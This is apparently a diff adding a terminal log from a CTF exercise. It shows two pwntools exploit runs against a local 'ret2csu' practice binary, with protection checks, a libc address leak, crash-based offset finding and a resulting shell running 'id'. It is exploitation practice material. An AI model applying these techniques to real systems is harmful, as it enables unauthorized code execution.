@@ -1,0 +1,66 @@
+$ python3 manual.py <<< id      # traditional, hand-assembled CSU
+
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    SHSTK:      Enabled
+    IBT:        Enabled
+    Stripped:   No
+[x] Starting local process '/tmp/tool_demo/ret2csu'
+[+] Starting local process '/tmp/tool_demo/ret2csu': pid 9565
+[+] HEX LEAK  : 0x7f37c3d8bd20
+[+] LIBC BASE : 0x7f37c3c83000
+Enter Data - uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+
+$ python3 solve_pwntemplate.py <<< id   # our template: Ret2Csu() one-liner
+
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    SHSTK:      Enabled
+    IBT:        Enabled
+    Stripped:   No
+    Arch:       amd64-64-little
+    RELRO:      Full RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+    FORTIFY:    Enabled
+[x] Starting local process '/tmp/tool_demo/ret2csu'
+[+] Starting local process '/tmp/tool_demo/ret2csu': pid 9589
+[*] Finding cyclic offset (local) for input index 1...
+[x] Starting local process '/tmp/tool_demo/ret2csu'
+[+] Starting local process '/tmp/tool_demo/ret2csu': pid 9590
+[*] Process '/tmp/tool_demo/ret2csu' stopped with exit code -11 (SIGSEGV) (pid 9590)
+[x] Parsing corefile...
+    Arch:      amd64-64-little
+    RIP:       0x401190
+    RSP:       0x7ffde9d686a8
+    Exe:       '/tmp/tool_demo/ret2csu' (0x400000)
+    Fault:     0x616161706161616f
+[+] Parsing corefile...: Done
+[!] cyclic_find() expected an integer argument <= 0xffffffff, you gave 0x616161706161616f
+    Unless you specified cyclic(..., n=8), you probably just want the first 4 bytes.
+    Truncating the data at 4 bytes.  Specify cyclic_find(..., n=8) to override this.
+[+] Cyclic offset found locally: 56
+[+] Extracted raw leak: 0x7f3940a18d20
+[+] libc base = 0x7f3940910000
+[*] Finding cyclic offset (local) for input index 1...
+[x] Starting local process '/tmp/tool_demo/ret2csu'
+[+] Starting local process '/tmp/tool_demo/ret2csu': pid 9591
+[*] Process '/tmp/tool_demo/ret2csu' stopped with exit code -11 (SIGSEGV) (pid 9591)
+[x] Parsing corefile...
+    Arch:      amd64-64-little
+    RIP:       0x401190
+    RSP:       0x7fff2a6c0508
+    Exe:       '/tmp/tool_demo/ret2csu' (0x400000)
+    Fault:     0x616161706161616f
+[+] Parsing corefile...: Done
+[+] Cyclic offset found locally: 56
+uid=1000(ctf) gid=1000(ctf) groups=1000(ctf)
+[*] Removed core.9591
+[*] Removed core.9590
